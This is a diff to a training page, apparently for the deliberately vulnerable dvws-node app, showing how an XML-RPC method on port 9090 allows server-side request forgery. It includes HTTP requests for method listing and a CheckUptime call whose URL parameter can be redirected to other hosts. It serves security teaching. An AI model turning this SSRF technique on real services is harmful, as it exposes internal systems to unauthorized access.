@@ -13,17 +13,43 @@ Certain APIs or RPC services might provide the function of obtaining data from o
 
 An XML-RPC service is available within port 9090 of the dvws-node application. Within the dvws-node application, a hint regarding usage of this XML-RPC service is shown within the code comments of `http://dvws.local/error.html`. This information can also be found by brute forcing the `http://dvws.local:9090/xmlrpc` server directly. 
 
+```
+POST /xmlrpc HTTP/1.1
+Host: dvws.local:9090
+User-Agent: Mozilla/5.0
+Content-Type: text/xml
+Connection: close
+
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>system.listMethods</methodName>
+  <params/>
+</methodCall>
+```
+
 A `dvws.CheckUptime` XML RPC method is available which makes a request to the `http://127.0.0.1/uptime` endpoint to retrieve system uptime information.
 
 ```
 POST /xmlrpc HTTP/1.1
 Host: dvws.local:9090
-User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4164.0 Safari/537.36 autochrome/red
+User-Agent: Mozilla/5.0
+Content-Type: text/xml
+Content-Length: 230
 Connection: close
-Content-Length: 174
-Content-Type: application/x-www-form-urlencoded
 
-<?xml version="1.0"?><methodCall><methodName>dvws.CheckUptime</methodName><params><param><value><string>http://127.0.0.1/uptime</string></value></param></params></methodCall>
+<?xml version="1.0"?>
+<methodCall>
+  <methodName>dvws.CheckUptime</methodName>
+  <params>
+    <param>
+      <value>
+        <string>http://127.0.0.1/uptime</string>
+      </value>
+    </param>
+  </params>
+</methodCall>
+
+
 ```
 
 The `<param><value><string>` element value can be changed to make requests to other entities. 
